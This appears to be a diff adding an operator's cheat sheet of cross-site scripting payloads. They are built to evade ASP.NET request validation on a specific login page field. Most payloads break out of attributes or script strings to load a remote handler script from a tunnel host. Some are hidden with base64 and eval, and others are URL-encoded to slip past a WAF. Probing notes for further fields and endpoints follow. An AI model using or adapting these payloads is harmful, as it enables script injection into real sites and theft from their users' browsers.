@@ -1,0 +1,85 @@
+====================================================================
+XSS PAYLOADS - ASP.NET Request Validation Bypass
+Target: /login.aspx (field: x_MANAGER_LOGIN_NAME) + /info.aspx
+Constraint: HttpRequestValidationException on 4.0.30319 / 4.8.4805
+   -> no '<' + [a-zA-Z] allowed in form values
+   -> tag-less, attribute-breakout payloads only
+Handler: https://unks.loca.lt/handler.js
+====================================================================
+
+--- 0. CANARY (locate reflection point first) -----------------------
+x_MANAGER_LOGIN_NAME=zzzzz8504695818
+# Find "zzzzz8504695818" in response HTML, note quoting context,
+# then pick the matching payload below.
+
+--- 1. DOUBLE-QUOTED ATTRIBUTE BREAKOUT (auto-fire, preferred) ------
+x_MANAGER_LOGIN_NAME=" onfocus="eval(atob('d2l0aChkb2N1bWVudClib2R5LmFwcGVuZENoaWxkKGNyZWF0ZUVsZW1lbnQoJ3NjcmlwdCcpKS5zcmM9J2h0dHBzOi8vdW5rcy5sb2NhLmx0L2hhbmRsZXIuanMn'))" autofocus="
+
+# Plaintext equivalent (longer, readable):
+x_MANAGER_LOGIN_NAME=" onfocus="s=document.createElement('script');s.src='https://unks.loca.lt/handler.js';document.body.appendChild(s)" autofocus="
+
+# Shorter bootstrap via with():
+x_MANAGER_LOGIN_NAME=" onfocus="with(document)body.appendChild(createElement('script')).src='https://unks.loca.lt/handler.js'" autofocus="
+
+# Fallback events (require interaction):
+x_MANAGER_LOGIN_NAME=" onmouseover="s=document.createElement('script');s.src='https://unks.loca.lt/handler.js';document.body.appendChild(s)" x="
+x_MANAGER_LOGIN_NAME=" onclick="s=document.createElement('script');s.src='https://unks.loca.lt/handler.js';document.body.appendChild(s)" x="
+
+# img onerror variant (no angle brackets, injected into existing tag):
+x_MANAGER_LOGIN_NAME=" onerror="s=document.createElement('script');s.src='https://unks.loca.lt/handler.js';document.body.appendChild(s)" src="
+
+--- 2. SINGLE-QUOTED ATTRIBUTE BREAKOUT ------------------------------
+x_MANAGER_LOGIN_NAME=' onfocus='eval(atob("d2l0aChkb2N1bWVudClib2R5LmFwcGVuZENoaWxkKGNyZWF0ZUVsZW1lbnQoJ3NjcmlwdCcpKS5zcmM9J2h0dHBzOi8vdW5rcy5sb2NhLmx0L2hhbmRsZXIuanMn'))" autofocus='
+
+x_MANAGER_LOGIN_NAME=' onfocus='s=document.createElement("script");s.src="https://unks.loca.lt/handler.js";document.body.appendChild(s)" autofocus='
+
+x_MANAGER_LOGIN_NAME=' onmouseover='s=document.createElement("script");s.src="https://unks.loca.lt/handler.js";document.body.appendChild(s)" x='
+
+--- 3. UNQUOTED / PARTIAL CONTEXT -----------------------------------
+x_MANAGER_LOGIN_NAME=zzzzz8504695818 onfocus=print() autofocus x=
+
+--- 4. JAVASCRIPT STRING CONTEXT BREAKOUT ---------------------------
+# If reflected as: var name = "zzzzz8504695818";
+x_MANAGER_LOGIN_NAME=";s=document.createElement('script');s.src='https://unks.loca.lt/handler.js';document.body.appendChild(s);//
+
+# If reflected as: var name = 'zzzzz8504695818';
+x_MANAGER_LOGIN_NAME=';s=document.createElement("script");s.src="https://unks.loca.lt/handler.js";document.body.appendChild(s);//
+
+--- 5. HTML COMMENT CONTEXT -----------------------------------------
+# If reflected inside <!-- ... -->:
+x_MANAGER_LOGIN_NAME=--><img src=x onerror="s=document.createElement('script');s.src='https://unks.loca.lt/handler.js';document.body.appendChild(s)">
+# NOTE: contains '<' - will trip request validation; only use if
+# validation is off for this specific field/page.
+
+--- 6. WAF / ENCODING BYPASS VARIANTS --------------------------------
+# Double URL-encoding:
+x_MANAGER_LOGIN_NAME=%2522%2520onfocus%253D%2522s%253Ddocument.createElement(%2527script%2527)%253Bs.src%253D%2527https%253A//unks.loca.lt/handler.js%2527%253Bdocument.body.appendChild(s)%2522%2520autofocus%253D%2522
+
+# Single URL-encoded, double-quoted variant (ready to send):
+x_MANAGER_LOGIN_NAME=%22+onfocus%3d%22s%3ddocument.createElement(%27script%27)%3bs.src%3d%27https%3a%2f%2funks.loca.lt%2fhandler.js%27%3bdocument.body.appendChild(s)%22+autofocus%3d%22
+
+# Single URL-encoded, single-quoted variant:
+x_MANAGER_LOGIN_NAME=%27+onfocus%3d%27s%3ddocument.createElement(%22script%22)%3bs.src%3d%22https%3a%2f%2funks.loca.lt%2fhandler.js%22%3bdocument.body.appendChild(s)%22+autofocus%3d%27
+
+--- 7. TEST OTHER FIELDS / ENDPOINTS ---------------------------------
+# Apply payloads 1-6 to every x_* field, including:
+x_MANAGER_PASSWORD=... (password fields sometimes reflect on failed login)
+# Also probe sibling endpoints (.ashx, .asmx, WebAPI, JSON POSTs) -
+# those often skip request validation (Request.Unvalidated / AllowHtml).
+
+--- BASE64 REFERENCE --------------------------------------------------
+d2l0aChkb2N1bWVudClib2R5LmFwcGVuZENoaWxkKGNyZWF0ZUVsZW1lbnQoJ3NjcmlwdCcpKS5zcmM9J2h0dHBzOi8vdW5rcy5sb2NhLmx0L2hhbmRsZXIuanMn
+= with(document)body.appendChild(createElement('script')).src='https://unks.loca.lt/handler.js'
+
+====================================================================
+NOTES
+- onfocus+autofocus preferred: fires on page render, no interaction.
+- If quotes come back HTML-encoded (&quot;), payloads 1-3 are dead;
+  move to JS-string context (4) or another param (7).
+- Check response headers for Content-Security-Policy; script-src
+  without unsafe-inline blocks all inline event handlers.
+- loca.lt tunnel = ephemeral; for stable testing host handler.js
+  on controlled infra.
+- HTTP page -> HTTPS script: allowed. HTTPS page -> HTTP script:
+  blocked (mixed content). Tunnel provides HTTPS, so OK either way.
+====================================================================
